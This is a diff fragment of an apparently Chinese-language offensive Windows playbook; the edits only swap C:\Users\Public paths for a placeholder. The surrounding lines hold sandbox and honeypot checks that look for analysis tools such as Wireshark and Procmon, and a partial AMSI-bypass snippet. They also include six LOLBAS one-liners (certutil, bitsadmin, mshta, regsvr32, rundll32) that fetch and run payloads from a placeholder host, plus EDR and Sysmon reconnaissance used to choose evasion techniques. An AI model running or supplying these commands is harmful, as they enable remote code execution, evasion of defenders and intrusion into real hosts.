@@ -199,7 +199,7 @@ echo test > /tmp/[随机名].txt; ls -l /tmp/[随机名].txt      # 写入-回�
 ```
 【看什么】四种响应里任一种给 `200` + 固定 body，或 `404` 但 body 长度完全一致且带"欢迎/请登录"文案 → 人工搭的。写入的文件 30 秒后消失或属性回滚 → 快照型沙箱。
 ```powershell
-Get-ChildItem C:\inetpub,C:\Users\Public -Recurse -File -ErrorAction SilentlyContinue |
+Get-ChildItem C:\inetpub,C:\Users\<USER> -Recurse -File -ErrorAction SilentlyContinue |
   Group-Object {$_.CreationTime.ToString('yyyy-MM-dd HH:mm:ss')} | Sort-Object Count -Descending | Select-Object -First 5 Count,Name
 Get-Process | Where-Object { $_.ProcessName -match 'wireshark|dumpcap|tcpdump|procmon|procexp|fiddler|mitmproxy|inetsim|cuckoo|volatility|api-monitor|regshot' } | Select-Object ProcessName,Id,Path
 ```
@@ -259,8 +259,8 @@ $g=$f.GetValue($null); [IntPtr]$ptr=$g; [Int32[]]$buf=@(0)
 
 ```cmd
 :: LOLBAS 六条（普通用户，全部签名二进制）
-certutil -urlcache -split -f http://[host]/[f].bin C:\Users\Public\a.dat
-bitsadmin /transfer j /download /priority normal http://[host]/[f].bin C:\Users\Public\a.dat
+certutil -urlcache -split -f http://[host]/[f].bin C:\Users\<USER>\a.dat
+bitsadmin /transfer j /download /priority normal http://[host]/[f].bin C:\Users\<USER>\a.dat
 mshta http://[host]/[f].hta
 regsvr32 /s /n /u /i:http://[host]/[f].sct scrobj.dll
 rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:http://[host]/[f].sct")
@@ -529,7 +529,7 @@ Get-WinEvent -FilterHashtable @{LogName='Security';Id=4688;StartTime=[时间]} -
 **① 把"防御栈判据"变成开打前的硬门槛**
 动手前跑完第 1–4 条的命令，输出落成一份 `[主机]-defense.md`，至少写清六项：EDR 产品与版本、minifilter 清单、ASR 规则 ID 与状态、Sysmon 是否在写、WEF 是否有订阅、出网端口矩阵。六项缺一项就不进入第 9 条的手法选择。
 ```powershell
-$out="C:\Users\Public\$env:COMPUTERNAME-defense.md"
+$out="C:\Users\<USER>\$env:COMPUTERNAME-defense.md"
 @("## $env:COMPUTERNAME $(Get-Date -f o)","### AV/EDR";(Get-CimInstance -Namespace root\SecurityCenter2 -ClassName AntiVirusProduct|Out-String),
  "### minifilter";(fltmc filters|Out-String),"### ASR";((Get-MpPreference).AttackSurfaceReductionRules_Ids -join ','),
  "### Sysmon";((Get-WinEvent -ListLog Microsoft-Windows-Sysmon/Operational -EA 0).RecordCount),
